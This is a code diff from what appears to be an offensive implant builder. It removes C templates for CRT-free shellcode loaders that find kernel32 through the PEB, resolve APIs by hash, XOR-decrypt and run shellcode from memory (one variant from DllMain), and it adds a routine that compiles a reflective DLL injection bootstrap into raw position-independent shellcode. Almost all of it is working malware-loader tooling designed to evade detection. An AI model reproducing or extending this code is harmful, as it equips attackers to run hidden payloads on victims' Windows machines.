-    u32_ n_names  = *(u32_*)(e + 0x18);
-    u32_ fn_rva   = *(u32_*)(e + 0x1C);
-    u32_ nm_rva   = *(u32_*)(e + 0x20);
-    u32_ ord_rva  = *(u32_*)(e + 0x24);
-    u32_* names   = (u32_*)(p + nm_rva);
-    u16_* ords    = (u16_*)(p + ord_rva);
-    u32_* funcs   = (u32_*)(p + fn_rva);
-    for (u32_ i = 0; i < n_names; i++) {{
-        const char* nm = (const char*)(p + names[i]);
-        if (hsh(nm) == want) return (pv_)(p + funcs[ords[i]]);
-    }}
-    return (pv_)0;
-}}
-
-static u64_ find_kernel32(void) {{
-    u64_ peb;
-    __asm__ volatile("movq %%gs:0x60, %0" : "=r"(peb));
-    u64_ ldr = *(u64_*)(peb + 0x18);                 // PEB->Ldr
-    u64_ head = ldr + 0x20;                          // InMemoryOrderModuleList head
-    u64_ link = *(u64_*)head;                        // first InMemoryOrderLinks
-    while (link != head) {{
-        u64_ entry = link - 0x10;                    // links sit at +0x10 in the entry
-        u64_ base = *(u64_*)(entry + 0x30);          // DllBase
-        u16_ nlen = *(u16_*)(entry + 0x58);          // BaseDllName.Length (bytes)
-        u64_ nbuf = *(u64_*)(entry + 0x60);          // BaseDllName.Buffer
-        if (base && nbuf && nlen && nlen <= 64) {{
-            if (hsh_w((const u16_*)nbuf, (u16_)(nlen / 2)) == H_KERNEL32)
-                return base;
-        }}
-        link = *(u64_*)(entry + 0x10);               // next InMemoryOrderLinks
-    }}
-    return 0;
-}}
-
-static void* memcpy_(void* dst, const void* src, u64_ n) {{
-    u8_* d = (u8_*)dst; const u8_* s = (const u8_*)src;
-    while (n--) *d++ = *s++;
-    return dst;
-}}
-
-static void xor_decrypt_(u8_* buf, u64_ len, u8_ key) {{
-    for (u64_ i = 0; i < len; i++) buf[i] ^= key;
-}}
-"""
-
-        if output_type == "dll":
-            loader_code = f"""
-// CRT-free wrapper for DLL output. Imports stay (a shared object has to bind
-// through its own IAT) but the mingw CRT string table is gone.
-typedef unsigned long long SIZE_T_;
-typedef unsigned long DWORD_;
-typedef int BOOL_;
-typedef void* LPVOID_;
-typedef void* HINSTANCE_;
-__declspec(dllimport) LPVOID_ __stdcall VirtualAlloc(LPVOID_ lpAddress,
-    SIZE_T_ dwSize, DWORD_ flAllocationType, DWORD_ flProtect);
-__declspec(dllimport) BOOL_ __stdcall VirtualProtect(LPVOID_ lpAddress,
-    SIZE_T_ dwSize, DWORD_ flNewProtect, DWORD_* lpflOldProtect);
-static void* memcpy_(void* dst, const void* src, SIZE_T_ n) {{
-    unsigned char* d = (unsigned char*)dst;
-    const unsigned char* s = (const unsigned char*)src;
-    while (n--) *d++ = *s++;
-    return dst;
-}}
-
-static void xor_decrypt_dll_(unsigned char* buf, SIZE_T_ len, unsigned char key) {{
-    for (SIZE_T_ i = 0; i < len; i++) buf[i] ^= key;
-}}
-
-static unsigned char shellcode[] = {{ {sc_array} }};
-{reloc_code}
-static const unsigned char build_pad[] = {{ {pad_array} }};
-static void execute_shellcode(void) {{
-    volatile unsigned char pad_sink = build_pad[(sizeof(build_pad)) - 1];
-    (void)pad_sink;
-    LPVOID_ mem = VirtualAlloc((LPVOID_)0, (SIZE_T_)sizeof(shellcode),
-                               (DWORD_)0x3000, (DWORD_)0x04);
-    if (!mem) return;
-    memcpy_(mem, shellcode, (SIZE_T_)sizeof(shellcode));
-    xor_decrypt_dll_((unsigned char*)mem, (SIZE_T_)sizeof(shellcode), (unsigned char){XOR_KEY});
-    apply_relocations((unsigned char*)mem);
-    DWORD_ old;
-    VirtualProtect(mem, (SIZE_T_)sizeof(shellcode), (DWORD_){exec_prot}, &old);
-    ((void(*)())mem)();
-}}
-BOOL_ __stdcall DllMain(HINSTANCE_ hDll, DWORD_ dwReason, LPVOID_ lpReserved) {{
-    if (dwReason == 1) execute_shellcode();
-    return (BOOL_)1;
-}}
-"""
-        else:
-            loader_code = f"""
-{import_free_prologue}
-
-// NOTE: fn_alloc MUST return a pointer. Returning int truncates the
-// allocation address to 32 bits (compiler emits movsxd on the result) and the
-// copy loop then writes to a sign-extended garbage address (dump-verified AV
-// write to 0xFFFFFFFF96390000).
-typedef void* (*fn_alloc)(void*, unsigned long long, unsigned long, unsigned long);
-typedef int (*fn_protect)(void*, unsigned long long, unsigned long, unsigned long*);
-
-static unsigned char shellcode[] = {{ {sc_array} }};
-{reloc_code}
-// build-randomisation pad: unreferenced-data entropy, kept for layout shift
-static const unsigned char build_pad[] = {{ {pad_array} }};
-void mainCRTStartup(void) {{
-    volatile unsigned char pad_sink = build_pad[(sizeof(build_pad)) - 1];
-    (void)pad_sink;
-    u64_ k32 = find_kernel32();
-    if (!k32) return;
-    fn_alloc pAlloc = (fn_alloc)find_export(k32, H_ALLOC);
-    fn_protect pProtect = (fn_protect)find_export(k32, H_PROTECT);
-    if (!pAlloc || !pProtect) return;
-    void* mem = (void*)pAlloc((void*)0, (unsigned long long)sizeof(shellcode),
-                              0x3000 /*MEM_COMMIT|MEM_RESERVE*/, 0x04 /*RW*/);
-    if (!mem) return;
-    memcpy_(mem, shellcode, (unsigned long long)sizeof(shellcode));
-    xor_decrypt_((u8_*)mem, (u64_)sizeof(shellcode), (u8_){XOR_KEY});
-    // Bias the compiler's VMA-0 absolute addresses by the real load address.
-    // No-op on x64 (RELOC_COUNT == 0).
-    apply_relocations((unsigned char*)mem);
-    unsigned long old = 0;
-    pProtect(mem, (unsigned long long)sizeof(shellcode), (unsigned long){exec_prot}, &old);
-    ((void(*)())mem)();
-}}
-"""
         stamped_path = os.path.join(build_path, "loader.c")
         with open(stamped_path, "w") as f:
             f.write(loader_code)
@@ -1290,6 +826,117 @@ void mainCRTStartup(void) {{
 
         with open(out_path, "rb") as f:
             return f.read()
+
+    async def _build_rdi_bootstrap(self, arch, build_path):
+        """Compile the RDI stage-0 bootstrap into raw PIC shellcode.
+
+        Follows the _build_clr_bootstrap pattern, but for the stage-0 loader:
+        compile src/loader/rdi_main.cc, assemble src/loader/rdi_entry.asm
+        (nasm -f win64), link both at image base 0 with scripts/linker_rdi.ld
+        and entry _rdi_entry, then objcopy --dump-section .text.
+
+        The linker script places _rdi_stage_end at the last byte of the dump
+        - exactly where esbuild.assemble_rdi appends the descriptor."""
+        if arch != "x64":
+            logger.error("RDI bootstrap requires x64 (rdi_entry.asm is win64 nasm)")
+            return None
+
+        src = os.path.join(build_path, "src", "loader", "rdi_main.cc")
+        asm = os.path.join(build_path, "src", "loader", "rdi_entry.asm")
+        if not os.path.exists(src) or not os.path.exists(asm):
+            logger.error("RDI bootstrap sources missing (src/loader/rdi_main.cc, rdi_entry.asm)")
+            return None
+
+        os.makedirs(os.path.join(build_path, "bin", "obj"), exist_ok=True)
+        obj_main = os.path.join(build_path, "bin", "obj", f"rdi_main.{arch}.obj")
+        obj_entry = os.path.join(build_path, "bin", "obj", f"rdi_entry.{arch}.obj")
+        exe = os.path.join(build_path, "bin", "obj", f"emeraldstrike.rdi.{arch}.exe")
+        bin_out = os.path.join(build_path, "bin", f"emeraldstrike.rdi.{arch}.bin")
+
+        # Find sysroot for cross-compilation headers (same logic as Makefile)
+        sysroot_flags = []
+        for candidate in ["/usr/x86_64-w64-mingw32", "/usr/i686-w64-mingw32",
+                          "C:/msys64/mingw64", "C:/msys64/mingw32"]:
+            if os.path.isdir(candidate):
+                sysroot_flags = [f"--sysroot={candidate}"]
+                break
+
+        # 1. Compile rdi_main.cc to a PIC object (same flag set as the CLR
+        #    bootstrap stubs).
+        compile_cmd = [
+            "clang", "-target", "x86_64-w64-mingw32", src, "-o", obj_main, "-c",
+            "-Os", "-nostdlib", "-fno-asynchronous-unwind-tables",
+            "-fno-ident", "-fno-builtin", "-s", "-w", "-std=c++20",
+            "-fno-exceptions", "-fno-stack-protector",
+            "-fno-function-sections", "-fno-zero-initialized-in-bss",
+            "-fpack-struct=8", "-mno-sse", "-masm=intel",
+            "-fms-extensions", "-fno-jump-tables",
+            f"-I{os.path.join(build_path, 'include')}",
+        ] + sysroot_flags
+
+        proc = await asyncio.create_subprocess_exec(
+            *compile_cmd,
+            cwd=build_path, env=_make_env(),
+            stdout=asyncio.subprocess.PIPE,
+            stderr=asyncio.subprocess.PIPE,
+        )
+        stdout, stderr = await _run_with_timeout(proc, 60, "RDI main compile")
+        if proc.returncode != 0:
+            logger.warning(f"RDI main compile failed: {stderr.decode(errors='replace')}")
+            return None
+
+        # 2. Assemble the stage-0 entry stub.
+        proc = await asyncio.create_subprocess_exec(
+            "nasm", "-f", "win64", asm, "-o", obj_entry,
+            cwd=build_path, env=_make_env(),
+            stdout=asyncio.subprocess.PIPE,
+            stderr=asyncio.subprocess.PIPE,
+        )
+        stdout, stderr = await _run_with_timeout(proc, 60, "RDI entry assemble")
+        if proc.returncode != 0:
+            logger.warning(f"RDI entry assembly failed: {stderr.decode(errors='replace')}")
+            return None
+
+        # 3. Link both at image base 0 with the RDI linker script.
+        link_cmd = [
+            "clang", "-target", "x86_64-w64-mingw32",
+            obj_main, obj_entry, "-o", exe,
+            "-nostdlib",
+            "-Wl,-Tscripts/linker_rdi.ld,--image-base,0,-e,_rdi_entry,-s",
+        ] + sysroot_flags
+
+        proc = await asyncio.create_subprocess_exec(
+            *link_cmd,
+            cwd=build_path, env=_make_env(),
+            stdout=asyncio.subprocess.PIPE,
+            stderr=asyncio.subprocess.PIPE,
+        )
+        stdout, stderr = await _run_with_timeout(proc, 60, "RDI bootstrap link")
+        if proc.returncode != 0:
+            logger.warning(f"RDI bootstrap link failed: {stderr.decode(errors='replace')}")
+            return None
+
+        # 4. Extract .text as the raw PIC bootstrap.
+        proc2 = await asyncio.create_subprocess_exec(
+            "objcopy", "--dump-section", f".text={bin_out}", exe,
+            cwd=build_path, env=_make_env(),
+            stdout=asyncio.subprocess.PIPE,
+            stderr=asyncio.subprocess.PIPE,
+        )
+        stdout2, stderr2 = await _run_with_timeout(proc2, 30, "RDI bootstrap extract")
+        if proc2.returncode != 0 or not os.path.exists(bin_out):
+            logger.warning(f"RDI bootstrap .text extraction failed: {stderr2.decode(errors='replace')}")
+            return None
+
+        with open(bin_out, "rb") as f:
+            data = f.read()
+
+        if len(data) < 256:
+            logger.error(f"RDI bootstrap too small ({len(data)} bytes), likely broken")
+            return None
+
+        logger.info(f"RDI bootstrap built: {len(data)} bytes")
+        return data
 
     async def _build_clr_bootstrap(self, arch, build_path):
         """Compile clr_bootstrap.cc into raw PIC shellcode for fork-and-run."""
